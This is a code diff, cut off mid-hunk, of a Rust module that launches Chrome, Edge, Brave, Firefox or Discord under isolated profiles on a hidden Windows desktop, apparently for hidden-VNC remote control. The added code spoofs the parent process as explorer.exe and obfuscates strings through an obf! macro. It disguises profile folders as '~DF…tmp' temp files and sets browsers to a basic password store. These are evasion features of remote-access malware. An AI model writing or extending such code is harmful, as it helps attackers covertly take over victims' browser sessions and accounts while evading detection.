@@ -1,13 +1,9 @@
 use anyhow::Result;
-use std::sync::atomic::Ordering;
-use shared::protocol::response::{ClientResponse, ResponseStatus};
-use shared::models::remotedesktop::RemoteDesktopResponse;
-use tokio::sync::mpsc;
+// Removed unused imports
 
 #[cfg(windows)]
-use windows::Win32::Foundation::{HWND, LPARAM, BOOL, TRUE, HANDLE, CloseHandle};
+use windows::Win32::Foundation::{HANDLE, CloseHandle};
 #[cfg(windows)]
-use windows::Win32::UI::Shell::ITaskbarList;
 
 #[cfg(windows)]
 pub struct JobGuard {
@@ -31,144 +27,6 @@ impl Drop for JobGuard {
 }
 
 #[cfg(windows)]
-pub struct IsolationContext<'a> {
-    pub target_pid: Option<u32>,
-    pub target_exe: Option<String>,
-    pub sys: &'a sysinfo::System,
-    pub taskbar: Option<ITaskbarList>,
-    pub found_main_hwnd: Option<HWND>,
-    pub target_width: u32,
-    pub target_height: u32,
-}
-
-#[cfg(windows)]
-pub fn is_descendant_of(child_pid: u32, target_pid: u32, sys: &sysinfo::System) -> bool {
-    if child_pid == target_pid {
-        return true;
-    }
-    let mut current_pid = child_pid;
-    while let Some(proc) = sys.process(sysinfo::Pid::from_u32(current_pid)) {
-        if let Some(parent_pid) = proc.parent() {
-            let p_pid = parent_pid.as_u32();
-            if p_pid == target_pid {
-                return true;
-            }
-            if p_pid == current_pid || p_pid == 0 {
-                break;
-            }
-            current_pid = p_pid;
-        } else {
-            break;
-        }
-    }
-    false
-}
-
-#[cfg(windows)]
-pub fn matches_exe_name(pid: u32, target_exe: &str, sys: &sysinfo::System) -> bool {
-    if let Some(proc) = sys.process(sysinfo::Pid::from_u32(pid)) {
-        let proc_name = proc.name().to_lowercase();
-        let matches_name = proc_name.contains(target_exe) || target_exe.contains(&proc_name);
-        if !matches_name {
-            return false;
-        }
-
-        // If it's a common browser/app we isolate, require our unique profile suffix in its command line
-        let name_lower = proc_name.to_lowercase();
-        if name_lower.contains("chrome") || name_lower.contains("msedge") || name_lower.contains("brave") || name_lower.contains("discord") || name_lower.contains("firefox") {
-            let cmd = proc.cmd();
-            let has_custom_profile = cmd.iter().any(|arg| arg.contains("cumster_avnc"));
-            if !has_custom_profile {
-                return false;
-            }
-        }
-        true
-    } else {
-        false
-    }
-}
-
-#[cfg(windows)]
-pub unsafe extern "system" fn isolate_windows_callback(
-    hwnd: HWND,
-    lparam: LPARAM,
-) -> BOOL {
-    unsafe {
-        let ctx = &mut *(lparam.0 as *mut IsolationContext);
-        use windows::Win32::UI::WindowsAndMessaging::{
-            GetWindowThreadProcessId, IsWindowVisible, GetWindowLongPtrW, SetWindowLongPtrW,
-            GWL_EXSTYLE, WS_EX_TOOLWINDOW, WS_EX_APPWINDOW, SetWindowPos, SWP_NOSIZE, SWP_NOZORDER,
-            SWP_NOACTIVATE, SWP_FRAMECHANGED, GetWindowTextW, WS_EX_NOACTIVATE,
-        };
-
-        if !IsWindowVisible(hwnd).as_bool() {
-            return TRUE;
-        }
-
-        let mut pid = 0;
-        GetWindowThreadProcessId(hwnd, Some(&mut pid));
-
-        if pid != 0 {
-            let mut matched = false;
-            if let Some(t_pid) = ctx.target_pid {
-                if is_descendant_of(pid, t_pid, ctx.sys) {
-                    matched = true;
-                }
-            }
-            if !matched {
-                if let Some(ref target_exe) = ctx.target_exe {
-                    if matches_exe_name(pid, target_exe, ctx.sys) {
-                        matched = true;
-                    }
-                }
-            }
-
-            if matched {
-                // Enforce toolwindow and strip appwindow styles to dynamically hide from taskbar & alt-tab
-                // Also prevent window activation via WS_EX_NOACTIVATE
-                let curr_style = GetWindowLongPtrW(hwnd, GWL_EXSTYLE);
-                let target_style = (curr_style & !(WS_EX_APPWINDOW.0 as isize)) | (WS_EX_TOOLWINDOW.0 as isize) | (WS_EX_NOACTIVATE.0 as isize);
-                if curr_style != target_style {
-                    let _ = SetWindowLongPtrW(hwnd, GWL_EXSTYLE, target_style);
-                }
-
-                // Force position offscreen and set size natively to target width/height if specified
-                let (w, h) = (ctx.target_width, ctx.target_height);
-                let flags = if w > 0 && h > 0 {
-                    SWP_NOZORDER | SWP_NOACTIVATE | SWP_FRAMECHANGED
-                } else {
-                    SWP_NOSIZE | SWP_NOZORDER | SWP_NOACTIVATE | SWP_FRAMECHANGED
-                };
-
-                let _ = SetWindowPos(
-                    hwnd,
-                    HWND::default(),
-                    30000,
-                    30000,
-                    w as i32,
-                    h as i32,
-                    flags,
-                );
-
-                // Call DeleteTab to remove it from the taskbar dynamically
-                if let Some(ref tb) = ctx.taskbar {
-                    let _ = tb.DeleteTab(hwnd);
-                }
-
-                // Identify the main application window (which must have a non-empty title)
-                if ctx.found_main_hwnd.is_none() {
-                    let mut title_buf = [0u16; 512];
-                    let len = GetWindowTextW(hwnd, &mut title_buf);
-                    if len > 0 {
-                        ctx.found_main_hwnd = Some(hwnd);
-                    }
-                }
-            }
-        }
-        TRUE
-    }
-}
-
 pub fn expand_env_vars(path: &str) -> String {
     let mut result = String::new();
     let mut chars = path.chars().peekable();
@@ -206,90 +64,55 @@ pub fn expand_env_vars(path: &str) -> String {
     result
 }
 
+#[cfg(windows)]
 pub fn parse_command_line(cmdline: &str) -> (String, Vec<String>) {
     let cmdline = cmdline.trim();
     if cmdline.is_empty() {
         return (String::new(), Vec::new());
     }
 
-    let mut program = String::new();
+    use windows::Win32::UI::Shell::CommandLineToArgvW;
+    use windows::Win32::Foundation::LocalFree;
+    use windows::core::PCWSTR;
+    use std::os::windows::ffi::OsStringExt;
+    use std::ffi::OsString;
+
+    let mut argc = 0;
     let mut args = Vec::new();
-    let mut chars = cmdline.chars().peekable();
-    
-    // First, extract the program path.
-    if cmdline.starts_with('"') {
-        chars.next(); // skip opening quote
-        while let Some(&c) = chars.peek() {
-            if c == '"' {
-                chars.next();
-                break;
-            }
-            program.push(chars.next().unwrap());
-        }
-    } else {
-        let cmdline_lower = cmdline.to_lowercase();
-        if let Some(exe_idx) = cmdline_lower.find(".exe") {
-            let end_idx = exe_idx + 4;
-            if end_idx == cmdline.len() || cmdline.chars().nth(end_idx) == Some(' ') {
-                program = cmdline[..end_idx].to_string();
-                for _ in 0..end_idx {
-                    chars.next();
-                }
-            } else {
-                while let Some(&c) = chars.peek() {
-                    if c == ' ' {
-                        break;
+    let mut program = String::new();
+
+    let mut cmdline_utf16: Vec<u16> = cmdline.encode_utf16().collect();
+    cmdline_utf16.push(0);
+
+    unsafe {
+        let argv = CommandLineToArgvW(PCWSTR(cmdline_utf16.as_ptr()), &mut argc);
+        if !argv.is_null() && argc > 0 {
+            let argv_slice = std::slice::from_raw_parts(argv, argc as usize);
+            for i in 0..argc {
+                let arg_ptr = argv_slice[i as usize];
+                if !arg_ptr.is_null() {
+                    let mut len = 0;
+                    while *arg_ptr.0.add(len) != 0 { len += 1; }
+                    let slice = std::slice::from_raw_parts(arg_ptr.0, len);
+                    let arg_str = OsString::from_wide(slice).to_string_lossy().into_owned();
+                    if i == 0 {
+                        program = arg_str;
+                    } else {
+                        args.push(arg_str);
                     }
-                    program.push(chars.next().unwrap());
                 }
             }
+            let _ = LocalFree(windows::Win32::Foundation::HLOCAL(argv as _));
         } else {
-            while let Some(&c) = chars.peek() {
-                if c == ' ' {
-                    break;
-                }
-                program.push(chars.next().unwrap());
-            }
+            program = cmdline.to_string();
         }
     }
-
-    // Now parse the arguments.
-    let mut current_arg = String::new();
-    let mut in_quotes = false;
-    let mut escaping = false;
-
-    while let Some(c) = chars.next() {
-        if escaping {
-            current_arg.push(c);
-            escaping = false;
-        } else if c == '\\' {
-            if chars.peek() == Some(&'"') {
-                escaping = true;
-            } else {
-                current_arg.push(c);
-            }
-        } else if c == '"' {
-            in_quotes = !in_quotes;
-        } else if c == ' ' && !in_quotes {
-            if !current_arg.is_empty() {
-                args.push(current_arg.clone());
-                current_arg.clear();
-            }
-        } else {
-            current_arg.push(c);
-        }
-    }
-
-    if !current_arg.is_empty() {
-        args.push(current_arg);
-    }
-
     (program, args)
 }
 
 pub fn find_latest_discord_exe() -> Option<String> {
-    let local_appdata = std::env::var("LOCALAPPDATA").ok()?;
-    let discord_dir = std::path::Path::new(&local_appdata).join("Discord");
+    let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()).ok()?;
+    let discord_dir = std::path::Path::new(&local_appdata).join(obf_macro::obf!("Discord").as_str());
     if !discord_dir.exists() {
         return None;
     }
@@ -309,7 +132,7 @@ pub fn find_latest_discord_exe() -> Option<String> {
                             .map(|s| s.parse::<u32>().unwrap_or(0))
                             .collect();
                         if latest_ver.is_none() || ver_parts > *latest_ver.as_ref().unwrap() {
-                            let exe_path = path.join("Discord.exe");
+                            let exe_path = path.join(obf_macro::obf!("Discord.exe").as_str());
                             if exe_path.exists() {
                                 latest_ver = Some(ver_parts);
                                 latest_path = Some(exe_path.to_string_lossy().to_string());
@@ -367,11 +190,11 @@ pub fn resolve_browser_path(program: &str) -> String {
     }
     
     let (exe_name, common_paths) = if prog_lower.contains("chrome") {
-        let local_appdata = std::env::var("LOCALAPPDATA").unwrap_or_default();
-        let program_files = std::env::var("ProgramFiles").unwrap_or_else(|_| "C:\\Program Files".to_string());
-        let program_files_x86 = std::env::var("ProgramFiles(x86)").unwrap_or_else(|_| "C:\\Program Files (x86)".to_string());
+        let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()).unwrap_or_default();
+        let program_files = std::env::var(obf_macro::obf!("ProgramFiles").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files").as_str().to_string());
+        let program_files_x86 = std::env::var(obf_macro::obf!("ProgramFiles(x86)").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files (x86)").as_str().to_string());
         (
-            "chrome.exe",
+            obf_macro::obf!("chrome.exe").as_str().to_string(),
             vec![
                 format!(r"{}\Google\Chrome\Application\chrome.exe", program_files),
                 format!(r"{}\Google\Chrome\Application\chrome.exe", program_files_x86),
@@ -379,30 +202,30 @@ pub fn resolve_browser_path(program: &str) -> String {
             ]
         )
     } else if prog_lower.contains("msedge") || prog_lower.contains("edge") {
-        let program_files = std::env::var("ProgramFiles").unwrap_or_else(|_| "C:\\Program Files".to_string());
-        let program_files_x86 = std::env::var("ProgramFiles(x86)").unwrap_or_else(|_| "C:\\Program Files (x86)".to_string());
+        let program_files = std::env::var(obf_macro::obf!("ProgramFiles").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files").as_str().to_string());
+        let program_files_x86 = std::env::var(obf_macro::obf!("ProgramFiles(x86)").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files (x86)").as_str().to_string());
         (
-            "msedge.exe",
+            obf_macro::obf!("msedge.exe").as_str().to_string(),
             vec![
                 format!(r"{}\Microsoft\Edge\Application\msedge.exe", program_files_x86),
                 format!(r"{}\Microsoft\Edge\Application\msedge.exe", program_files),
             ]
         )
     } else if prog_lower.contains("brave") {
-        let local_appdata = std::env::var("LOCALAPPDATA").unwrap_or_default();
-        let program_files = std::env::var("ProgramFiles").unwrap_or_else(|_| "C:\\Program Files".to_string());
+        let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()).unwrap_or_default();
+        let program_files = std::env::var(obf_macro::obf!("ProgramFiles").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files").as_str().to_string());
         (
-            "brave.exe",
+            obf_macro::obf!("brave.exe").as_str().to_string(),
             vec![
                 format!(r"{}\BraveSoftware\Brave-Browser\Application\brave.exe", program_files),
                 format!(r"{}\BraveSoftware\Brave-Browser\Application\brave.exe", local_appdata),
             ]
         )
     } else if prog_lower.contains("firefox") {
-        let program_files = std::env::var("ProgramFiles").unwrap_or_else(|_| "C:\\Program Files".to_string());
-        let program_files_x86 = std::env::var("ProgramFiles(x86)").unwrap_or_else(|_| "C:\\Program Files (x86)".to_string());
+        let program_files = std::env::var(obf_macro::obf!("ProgramFiles").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files").as_str().to_string());
+        let program_files_x86 = std::env::var(obf_macro::obf!("ProgramFiles(x86)").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files (x86)").as_str().to_string());
         (
-            "firefox.exe",
+            obf_macro::obf!("firefox.exe").as_str().to_string(),
             vec![
                 format!(r"{}\Mozilla Firefox\firefox.exe", program_files),
                 format!(r"{}\Mozilla Firefox\firefox.exe", program_files_x86),
@@ -413,7 +236,7 @@ pub fn resolve_browser_path(program: &str) -> String {
     };
     
     // 1. Try registry lookup
-    if let Some(reg_path) = find_browser_in_registry(exe_name) {
+    if let Some(reg_path) = find_browser_in_registry(&exe_name) {
         tracing::info!("aVNC Registry Lookup: Resolved '{}' via App Paths to '{}'", program, reg_path);
         return reg_path;
     }
@@ -430,14 +253,14 @@ pub fn resolve_browser_path(program: &str) -> String {
 }
 
 pub fn cleanup_old_profiles() {
-    if let Ok(local_appdata) = std::env::var("LOCALAPPDATA") {
-        let path = std::path::Path::new(&local_appdata);
-        if let Ok(entries) = std::fs::read_dir(path) {
+    if let Ok(local_appdata) = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()) {
+        let temp_path = std::path::PathBuf::from(local_appdata).join(obf_macro::obf!("Temp").as_str());
+        if let Ok(entries) = std::fs::read_dir(temp_path) {
             for entry in entries.flatten() {
                 let p = entry.path();
                 if p.is_dir() {
                     if let Some(name) = p.file_name().and_then(|n| n.to_str()) {
-                        if name.starts_with("cumster_avnc_") {
+                        if name.starts_with("~DF") && name.ends_with(".tmp") {
                             let _ = std::fs::remove_dir_all(&p);
                         }
                     }
@@ -448,215 +271,439 @@ pub fn cleanup_old_profiles() {
 }
 
 #[cfg(windows)]
+
+#[cfg(windows)]
+use windows::Win32::System::StationsAndDesktops::{HDESK, CreateDesktopW, CloseDesktop, SetThreadDesktop, GetThreadDesktop, DESKTOP_CONTROL_FLAGS};
+#[cfg(windows)]
+use windows::core::{PCWSTR, HSTRING, PWSTR};
+
+#[cfg(windows)]
+pub struct VirtualDesktop {
+    pub hdesk: HDESK,
+    pub name: String,
+    pub original_hdesk: HDESK,
+}
+
+#[cfg(windows)]
+impl VirtualDesktop {
+    pub fn create(name: &str) -> Result<Self> {
+        unsafe {
+            use windows::Win32::System::Threading::GetCurrentThreadId;
+            let original_hdesk = GetThreadDesktop(GetCurrentThreadId())
+                .map_err(|e| anyhow::anyhow!("GetThreadDesktop failed: {}", e))?;
+            
+            let hstring = HSTRING::from(name);
+            let hdesk = CreateDesktopW(
+                &hstring,
+                PCWSTR::null(),
+                None,
+                DESKTOP_CONTROL_FLAGS(0),
+                0x01FF | 0x000F0000, // DESKTOP_ALL_ACCESS
+                None,
+            ).map_err(|e| anyhow::anyhow!("CreateDesktopW failed: {}", e))?;
+            
+            Ok(Self { hdesk, name: name.to_string(), original_hdesk })
+        }
+    }
+
+    pub fn switch_thread(&self) -> Result<()> {
+        unsafe {
+            SetThreadDesktop(self.hdesk).map_err(|e| anyhow::anyhow!("SetThreadDesktop failed: {}", e))?;
+            Ok(())
+        }
+    }
+}
+
+#[cfg(windows)]
+impl Drop for VirtualDesktop {
+    fn drop(&mut self) {
+        unsafe {
+            let _ = SetThreadDesktop(self.original_hdesk);
+            let _ = CloseDesktop(self.hdesk);
+        }
+    }
+}
+
+fn create_env_block(appdata: &str, local_appdata: &str) -> Vec<u16> {
+    use std::collections::BTreeMap;
+    
+    // BTreeMap keeps keys sorted. We use uppercased keys for sorting, 
+    // but we need to store the original casing for the environment string.
+    let mut vars: BTreeMap<String, String> = std::env::vars()
+        .map(|(k, v)| (k.to_uppercase(), format!("{}={}", k, v)))
+        .collect();
+        
+    vars.insert(obf_macro::obf!("APPDATA").as_str().to_string(), format!("APPDATA={}", appdata));
+    vars.insert(obf_macro::obf!("LOCALAPPDATA").as_str().to_string(), format!("LOCALAPPDATA={}", local_appdata));
+    
+    let mut block = Vec::with_capacity(vars.values().map(|v| v.len() + 1).sum::<usize>() + 1);
+    for v in vars.values() {
+        block.extend(v.encode_utf16());
+        block.push(0);
+    }
+    block.push(0);
+    block
+}
+
+#[cfg(windows)]
 pub fn spawn_isolated_app(
     raw_path: &str,
     job_guard: &mut JobGuard,
+    desktop_name: Option<&str>,
 ) -> Result<(u32, std::path::PathBuf)> {
     cleanup_old_profiles();
 
     let expanded_cmdline = expand_env_vars(raw_path);
     let (mut program, mut args) = parse_command_line(&expanded_cmdline);
 
-    // Intercept Discord launcher to run the direct executable with a custom user data directory
     if program.to_lowercase().contains("discord\\update.exe") {
         if let Some(real_discord) = find_latest_discord_exe() {
             tracing::info!("aVNC: Intercepted Discord launcher, resolved to direct exe: '{}'", real_discord);
             program = real_discord;
-            args = Vec::new(); // Clear launcher arguments
+            args = Vec::new();
         }
     }
 
     let resolved_program = resolve_browser_path(&program);
     tracing::info!("aVNC: Spawning isolated program: '{}' (resolved from '{}') with args {:?}", resolved_program, program, args);
 
-    let local_appdata = std::env::var("LOCALAPPDATA")
+    let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str())
         .unwrap_or_else(|_| std::env::temp_dir().to_string_lossy().to_string());
     
-    // Generate a unique timestamp-based profile directory to prevent concurrent session conflicts
     let ts = std::time::SystemTime::now()
         .duration_since(std::time::UNIX_EPOCH)
         .map(|d| d.as_nanos())
         .unwrap_or(0);
-    let avnc_profile_dir = std::path::PathBuf::from(local_appdata).join(format!("cumster_avnc_{}", ts));
-    let avnc_appdata = avnc_profile_dir.join("Roaming");
-    let avnc_localappdata = avnc_profile_dir.join("Local");
+    let avnc_profile_dir = std::path::PathBuf::from(&local_appdata).join(obf_macro::obf!("Temp").as_str()).join(format!("~DF{:016X}.tmp", ts));
+    let avnc_appdata = avnc_profile_dir.join(obf_macro::obf!("Roaming").as_str());
+    let avnc_localappdata = avnc_profile_dir.join(obf_macro::obf!("Local").as_str());
     let _ = std::fs::create_dir_all(&avnc_appdata);
     let _ = std::fs::create_dir_all(&avnc_localappdata);
 
-    let mut cmd = std::process::Command::new(&resolved_program);
-    cmd.args(&args);
-
-    // Isolate user profiles by redirecting the standard APPDATA directory
-    cmd.env("APPDATA", &avnc_appdata);
-
-    // For common browsers and Discord, also explicitly specify a custom user data directory
+    let mut full_cmdline = format!("\"{}\"", resolved_program);
+    
     let prog_lower = resolved_program.to_lowercase();
     let is_chromium = prog_lower.contains("chrome") || prog_lower.contains("msedge") || prog_lower.contains("brave");
     
     if is_chromium {
         let user_data = if prog_lower.contains("chrome") {
-            avnc_localappdata.join("Google").join("Chrome").join("User Data")
+            avnc_localappdata.join(obf_macro::obf!("Google").as_str()).join(obf_macro::obf!("Chrome").as_str()).join(obf_macro::obf!("User Data").as_str())
         } else if prog_lower.contains("msedge") {
-            avnc_localappdata.join("Microsoft").join("Edge").join("User Data")
+            avnc_localappdata.join(obf_macro::obf!("Microsoft").as_str()).join(obf_macro::obf!("Edge").as_str()).join(obf_macro::obf!("User Data").as_str())
         } else {
-            avnc_localappdata.join("BraveSoftware").join("Brave-Browser").join("User Data")
+            avnc_localappdata.join(obf_macro::obf!("BraveSoftware").as_str()).join(obf_macro::obf!("Brave-Browser").as_str()).join(obf_macro::obf!("User Data").as_str())
         };
         let _ = std::fs::create_dir_all(&user_data);
-        cmd.arg(format!("--user-data-dir={}", user_data.to_string_lossy()));
-        cmd.arg("--no-first-run");
-        cmd.arg("--no-default-browser-check");
-        cmd.arg("--disable-gpu");
-        cmd.arg("--disable-software-rasterizer");
-        cmd.arg("--disable-gpu-compositing");
-        cmd.arg("--disable-gpu-rasterization");
-        
-        // Premium Chromium isolation and performance flags
-        cmd.arg("--password-store=basic");
-        cmd.arg("--use-mock-keychain");
-        cmd.arg("--disable-sync");
-        cmd.arg("--disable-background-networking");
-        cmd.arg("--disable-component-update");
-        cmd.arg("--disable-extensions");
+        args.push(format!("--user-data-dir={}", user_data.to_string_lossy()));
+        args.push(obf_macro::obf!("--no-first-run").as_str().to_string());
+        args.push(obf_macro::obf!("--no-default-browser-check").as_str().to_string());
+        args.push(obf_macro::obf!("--disable-gpu").as_str().to_string());
+        args.push(obf_macro::obf!("--disable-gpu-compositing").as_str().to_string());
+        args.push(obf_macro::obf!("--disable-gpu-rasterization").as_str().to_string());
+        args.push(obf_macro::obf!("--password-store=basic").as_str().to_string());
+        args.push(obf_macro::obf!("--use-mock-keychain").as_str().to_string());
+        args.push(obf_macro::obf!("--disable-sync").as_str().to_string());
+        args.push(obf_macro::obf!("--disable-background-networking").as_str().to_string());
+        args.push(obf_macro::obf!("--disable-component-update").as_str().to_string());
+        args.push(obf_macro::obf!("--disable-extensions").as_str().to_string());
+        args.push(obf_macro::obf!("--start-maximized").as_str().to_string());
     } else if prog_lower.contains("discord.exe") {
-        let user_data = avnc_localappdata.join("Discord").join("User Data");
+        let user_data = avnc_localappdata.join(obf_macro::obf!("Discord").as_str()).join(obf_macro::obf!("User Data").as_str());
         let _ = std::fs::create_dir_all(&user_data);
-        cmd.arg(format!("--user-data-dir={}", user_data.to_string_lossy()));
-        cmd.arg("--disable-gpu");
-        cmd.arg("--disable-software-rasterizer");
-        cmd.arg("--disable-gpu-compositing");
-        cmd.arg("--disable-gpu-rasterization");
-    } else if prog_lower.contains("firefox.exe") {
-        let user_data = avnc_localappdata.join("Mozilla").join("Firefox").join("Profiles").join("cumster");
+        args.push(format!("--user-data-dir={}", user_data.to_string_lossy()));
+        args.push(obf_macro::obf!("--disable-gpu").as_str().to_string());
+        args.push(obf_macro::obf!("--disable-gpu-compositing").as_str().to_string());
+        args.push(obf_macro::obf!("--disable-gpu-rasterization").as_str().to_string());
+    } else if prog_lower.contains(obf_macro::obf!("firefox.exe").as_str()) {
+        let user_data = avnc_localappdata.join(obf_macro::obf!("Mozilla").as_str()).join(obf_macro::obf!("Firefox").as_str()).join(obf_macro::obf!("Profiles").as_str()).join(obf_macro::obf!("cumster").as_str());
         let _ = std::fs::create_dir_all(&user_data);
-        cmd.arg("-no-remote");
-        cmd.arg("-profile");
-        cmd.arg(user_data.to_string_lossy().to_string());
+        
+        let user_js_path = user_data.join("user.js");
+        let prefs = "user_pref(\"layers.acceleration.disabled\", true);\n\
+                     user_pref(\"gfx.direct2d.disabled\", true);\n\
+                     user_pref(\"gfx.webrender.all\", false);\n\
+                     user_pref(\"gfx.webrender.software\", true);\n";
+        let _ = std::fs::write(user_js_path, prefs);
+
+        args.push(obf_macro::obf!("-no-remote").as_str().to_string());
+        args.push(obf_macro::obf!("-profile").as_str().to_string());
+        args.push(user_data.to_string_lossy().to_string());
     }
 
-    let child = cmd.spawn()?;
-    let pid = child.id();
-    tracing::info!("aVNC: Spawning returned PID: {}", pid);
+    for arg in args {
+        full_cmdline.push(' ');
+        full_cmdline.push_str(&arg);
+    }
 
-    if let Some(job) = job_guard.handle {
-        use std::os::windows::io::AsRawHandle;
-        let proc_handle = HANDLE(child.as_raw_handle() as isize);
-        unsafe {
-            let _ = windows::Win32::System::JobObjects::AssignProcessToJobObject(job, proc_handle);
+    let mut env_block = create_env_block(&avnc_appdata.to_string_lossy(), &avnc_localappdata.to_string_lossy());
+    let mut cmdline_utf16: Vec<u16> = full_cmdline.encode_utf16().collect();
+    cmdline_utf16.push(0);
+    
+    use windows::Win32::System::Threading::{CreateProcessW, PROCESS_INFORMATION, NORMAL_PRIORITY_CLASS, STARTF_USESHOWWINDOW, CREATE_UNICODE_ENVIRONMENT, InitializeProcThreadAttributeList, UpdateProcThreadAttribute, DeleteProcThreadAttributeList};
+    use windows::Win32::UI::WindowsAndMessaging::SW_SHOWMAXIMIZED;
+    use windows::Win32::System::Threading::{PROC_THREAD_ATTRIBUTE_PARENT_PROCESS, STARTUPINFOEXW};
+    use windows::Win32::Foundation::{HANDLE, CloseHandle, BOOL};
+
+    // 1. Find explorer.exe to spoof as parent
+    let mut parent_handle: Option<HANDLE> = None;
+    unsafe {
+        use windows::Win32::System::Diagnostics::ToolHelp::{CreateToolhelp32Snapshot, Process32FirstW, Process32NextW, PROCESSENTRY32W, TH32CS_SNAPPROCESS};
+        use windows::Win32::System::Threading::{OpenProcess, PROCESS_CREATE_PROCESS};
+        let snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+        if let Ok(snapshot) = snapshot {
+            if !snapshot.is_invalid() {
+                let mut pe32 = PROCESSENTRY32W::default();
+                pe32.dwSize = std::mem::size_of::<PROCESSENTRY32W>() as u32;
+                if Process32FirstW(snapshot, &mut pe32).is_ok() {
+                    loop {
+                        let name = String::from_utf16_lossy(&pe32.szExeFile);
+                        if name.starts_with(obf_macro::obf!("explorer.exe").as_str()) {
+                            if let Ok(h) = OpenProcess(PROCESS_CREATE_PROCESS, BOOL(0), pe32.th32ProcessID) {
+                                parent_handle = Some(h);
+                                break;
+                            }
+                        }
+                        if Process32NextW(snapshot, &mut pe32).is_err() {
+                            break;
+                        }
+                    }
+                }
+                let _ = CloseHandle(snapshot);
+            }
         }
     }
 
-    Ok((pid, avnc_profile_dir))
-}
+    let mut siex = STARTUPINFOEXW::default();
+    siex.StartupInfo.cb = std::mem::size_of::<STARTUPINFOEXW>() as u32;
+    siex.StartupInfo.dwFlags = STARTF_USESHOWWINDOW;
+    siex.StartupInfo.wShowWindow = SW_SHOWMAXIMIZED.0 as u16;
+    
+    let mut _desk_utf16 = Vec::new();
+    if let Some(dname) = desktop_name {
+        _desk_utf16 = format!("{}\0", dname).encode_utf16().collect();
+        siex.StartupInfo.lpDesktop = PWSTR(_desk_utf16.as_mut_ptr());
+    }
 
-#[cfg(windows)]
-pub fn find_target_window(
-    app_path: &Option<String>,
-    target_pid: Option<u32>,
-    action_width: u32,
-    action_height: u32,
-    sys: &mut sysinfo::System,
-    taskbar: &Option<ITaskbarList>,
-    state: &crate::plugins::remotedesktop::RemoteDesktopState,
-    tx: &mpsc::Sender<ClientResponse>,
-) -> Result<Option<(HWND, Option<String>)>> {
-    let mut target_exe = None;
-    if let Some(path) = app_path {
-        let path_lower = path.to_lowercase();
-        if path_lower.contains("discord") {
-            target_exe = Some("discord".to_string());
-        } else if path_lower.contains("chrome") {
-            target_exe = Some("chrome".to_string());
-        } else if path_lower.contains("msedge") {
-            target_exe = Some("msedge".to_string());
-        } else if path_lower.contains("brave") {
-            target_exe = Some("brave".to_string());
-        } else if path_lower.contains("firefox") {
-            target_exe = Some("firefox".to_string());
-        } else {
-            let expanded = expand_env_vars(path);
-            let (program, _) = parse_command_line(&expanded);
-            if let Some(filename) = program.split('\\').last() {
-                let exe_name = filename.replace(".exe", "").to_lowercase();
-                if !exe_name.is_empty() {
-                    target_exe = Some(exe_name);
+    let mut attr_size = 0;
+    unsafe {
+        let _ = InitializeProcThreadAttributeList(windows::Win32::System::Threading::LPPROC_THREAD_ATTRIBUTE_LIST::default(), 1, 0, &mut attr_size);
+    }
+    
+    let mut attr_list = vec![0u8; attr_size];
+    let lp_attr_list = windows::Win32::System::Threading::LPPROC_THREAD_ATTRIBUTE_LIST(attr_list.as_mut_ptr() as *mut _);
+    
+    let mut process_flags = NORMAL_PRIORITY_CLASS | CREATE_UNICODE_ENVIRONMENT;
+    
+    unsafe {
+        if InitializeProcThreadAttributeList(lp_attr_list, 1, 0, &mut attr_size).is_ok() {
+            if let Some(h) = parent_handle {
+                let h_ptr = h.0 as *mut std::ffi::c_void;
+                if UpdateProcThreadAttribute(
+                    lp_attr_list,
+                    0,
+                    PROC_THREAD_ATTRIBUTE_PARENT_PROCESS as usize,
+                    Some(&h_ptr as *const _ as *const std::ffi::c_void),
+                    std::mem::size_of::<HANDLE>(),
+                    None,
+                    None,
+                ).is_ok() {
+                    siex.lpAttributeList = lp_attr_list;
+                    process_flags |= windows::Win32::System::Threading::EXTENDED_STARTUPINFO_PRESENT;
+                    tracing::info!("aVNC: PPID Spoofing enabled (parent: explorer.exe)");
                 }
             }
         }
     }
 
-    tracing::info!("aVNC: Searching for window with PID={:?}, exe={:?}", target_pid, target_exe);
-    let mut target_hwnd = None;
-    for _ in 0..150 {
-        sys.refresh_processes();
-        let mut ctx = IsolationContext {
-            target_pid,
-            target_exe: target_exe.clone(),
-            sys,
-            taskbar: taskbar.clone(),
-            found_main_hwnd: None,
-            target_width: action_width,
-            target_height: action_height,
-        };
-        unsafe {
-            let _ = windows::Win32::UI::WindowsAndMessaging::EnumWindows(
-                Some(isolate_windows_callback),
-                LPARAM(&mut ctx as *mut IsolationContext as isize),
-            );
+    let mut pi = PROCESS_INFORMATION::default();
+
+    unsafe {
+        CreateProcessW(
+            PCWSTR::null(),
+            PWSTR(cmdline_utf16.as_mut_ptr()),
+            None,
+            None,
+            BOOL(0),
+            process_flags,
+            Some(env_block.as_mut_ptr() as *const _),
+            PCWSTR::null(),
+            &mut siex.StartupInfo,
+            &mut pi,
+        ).map_err(|e| anyhow::anyhow!("CreateProcessW failed: {}", e))?;
+        
+        let _ = CloseHandle(pi.hThread);
+        
+        if let Some(h) = parent_handle {
+            let _ = CloseHandle(h);
         }
-        if let Some(hwnd) = ctx.found_main_hwnd {
-            tracing::info!("aVNC: Found target HWND: {:?}", hwnd);
-            target_hwnd = Some(hwnd);
-            state.target_hwnd.store(hwnd.0 as usize, Ordering::Release);
-            break;
+        
+        if process_flags & windows::Win32::System::Threading::EXTENDED_STARTUPINFO_PRESENT != windows::Win32::System::Threading::PROCESS_CREATION_FLAGS(0) {
+            DeleteProcThreadAttributeList(lp_attr_list);
         }
-        std::thread::sleep(std::time::Duration::from_millis(100));
+        
+        if let Some(job) = job_guard.handle {
+            let _ = windows::Win32::System::JobObjects::AssignProcessToJobObject(job, pi.hProcess);
+        }
+        let _ = CloseHandle(pi.hProcess);
     }
 
-    if target_hwnd.is_none() {
